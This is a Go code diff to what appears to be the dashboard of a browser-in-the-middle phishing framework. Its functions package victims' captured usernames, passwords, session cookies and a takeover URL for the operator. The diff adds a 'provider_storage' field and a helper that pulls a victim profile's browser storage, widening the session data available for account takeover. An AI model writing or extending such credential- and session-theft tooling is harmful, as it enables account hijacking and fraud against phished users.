@@ -931,26 +931,27 @@ func (ds *DashboardServer) cookiePayloadForSession(s *database.Session, link *da
 	username := firstNonEmpty(s.Username, linkUsername(link))
 	password := firstNonEmpty(s.Password, linkPassword(link))
 	return map[string]interface{}{
-		"session_id":     sessionID,
-		"link_token":     linkToken,
-		"link_label":     linkLabel,
-		"phishlet":       s.Phishlet,
-		"kind":           linkKind(link, s.Phishlet),
-		"username":       username,
-		"password":       password,
-		"remote_addr":    s.RemoteAddr,
-		"landing_url":    s.LandingURL,
-		"create_time":    s.CreateTime,
-		"cookies":        cookies,
-		"target_url":     targetURL,
-		"takeover_url":   s.Custom["bitm_takeover_url"],
-		"provider_label": firstNonEmpty(custom["provider_label"], linkCustom(lc, "provider_label")),
-		"provider_host":  firstNonEmpty(custom["provider_host"], linkCustom(lc, "provider_host")),
-		"provider_url":   firstNonEmpty(custom["provider_url"], linkCustom(lc, "provider_url")),
-		"campaign":       firstNonEmpty(custom["campaign"], linkCustom(lc, "campaign")),
-		"status":         firstNonEmpty(custom["verification_status"], linkCustom(lc, "verification_status")),
-		"count":          len(cookies),
-		"cookie_header":  cookieHeaderFromExports(cookies),
+		"session_id":       sessionID,
+		"link_token":       linkToken,
+		"link_label":       linkLabel,
+		"phishlet":         s.Phishlet,
+		"kind":             linkKind(link, s.Phishlet),
+		"username":         username,
+		"password":         password,
+		"remote_addr":      s.RemoteAddr,
+		"landing_url":      s.LandingURL,
+		"create_time":      s.CreateTime,
+		"cookies":          cookies,
+		"target_url":       targetURL,
+		"takeover_url":     s.Custom["bitm_takeover_url"],
+		"provider_label":   firstNonEmpty(custom["provider_label"], linkCustom(lc, "provider_label")),
+		"provider_host":    firstNonEmpty(custom["provider_host"], linkCustom(lc, "provider_host")),
+		"provider_url":     firstNonEmpty(custom["provider_url"], linkCustom(lc, "provider_url")),
+		"campaign":         firstNonEmpty(custom["campaign"], linkCustom(lc, "campaign")),
+		"status":           firstNonEmpty(custom["verification_status"], linkCustom(lc, "verification_status")),
+		"provider_storage": firstNonEmpty(custom["provider_storage"], linkCustom(lc, "provider_storage")),
+		"count":            len(cookies),
+		"cookie_header":    cookieHeaderFromExports(cookies),
 	}
 }
 
@@ -1014,24 +1015,40 @@ func (ds *DashboardServer) cookiePayloadForLink(link *database.BitmLink) map[str
 		status = "verified"
 	}
 	return map[string]interface{}{
-		"session_id":     sessionID,
-		"link_token":     link.Token,
-		"link_label":     link.Label,
-		"phishlet":       link.Phishlet,
-		"kind":           linkKind(link, link.Phishlet),
-		"username":       link.Username,
-		"password":       link.Password,
-		"landing_url":    link.LandingURL,
-		"cookies":        cookies,
-		"target_url":     targetURL,
-		"takeover_url":   link.TakeoverURL,
-		"provider_label": link.Custom["provider_label"],
-		"provider_host":  link.Custom["provider_host"],
-		"provider_url":   link.Custom["provider_url"],
-		"campaign":       link.Custom["campaign"],
-		"status":         status,
-		"count":          len(cookies),
-		"cookie_header":  cookieHeaderFromExports(cookies),
+		"session_id":       sessionID,
+		"link_token":       link.Token,
+		"link_label":       link.Label,
+		"phishlet":         link.Phishlet,
+		"kind":             linkKind(link, link.Phishlet),
+		"username":         link.Username,
+		"password":         link.Password,
+		"landing_url":      link.LandingURL,
+		"cookies":          cookies,
+		"target_url":       targetURL,
+		"takeover_url":     link.TakeoverURL,
+		"provider_label":   link.Custom["provider_label"],
+		"provider_host":    link.Custom["provider_host"],
+		"provider_url":     link.Custom["provider_url"],
+		"campaign":         link.Custom["campaign"],
+		"status":           status,
+		"provider_storage": link.Custom["provider_storage"],
+		"count":            len(cookies),
+		"cookie_header":    cookieHeaderFromExports(cookies),
+	}
+}
+
+func (ds *DashboardServer) attachProviderStorage(payload map[string]interface{}, token string, isDynamic bool) {
+	if payload == nil || !isDynamic || ds == nil || ds.hp == nil || ds.hp.bitm == nil || strings.TrimSpace(token) == "" {
+		return
+	}
+	if s, _ := payload["provider_storage"].(string); strings.TrimSpace(s) != "" {
+		return
+	}
+	if !ds.hp.bitm.profileExists(token) {
+		return
+	}
+	if raw := ds.hp.bitm.ensureDynamicStorage(token, 12*time.Second); raw != "" {
+		payload["provider_storage"] = raw
 	}
 }
 
@@ -1054,6 +1071,9 @@ func (ds *DashboardServer) handleSessionCookies(w http.ResponseWriter, r *http.R
 	if payload == nil {
 		jsonErr(w, 404, "session not found")
 		return
+	}
+	if strings.EqualFold(s.Phishlet, "dynamic") {
+		ds.attachProviderStorage(payload, strings.TrimSpace(s.Custom["bitm_token"]), true)
 	}
 	writeJSON(w, 200, payload)
 }
@@ -1098,6 +1118,8 @@ func (ds *DashboardServer) handleBitmLinkCookies(w http.ResponseWriter, r *http.
 	if payload["target_url"] == "" {
 		payload["target_url"] = ds.sessionTargetURL(s)
 	}
+	isDynamic := strings.EqualFold(link.Kind, "dynamic") || strings.EqualFold(link.Phishlet, "dynamic")
+	ds.attachProviderStorage(payload, link.Token, isDynamic)
 	writeJSON(w, 200, payload)
 }
 
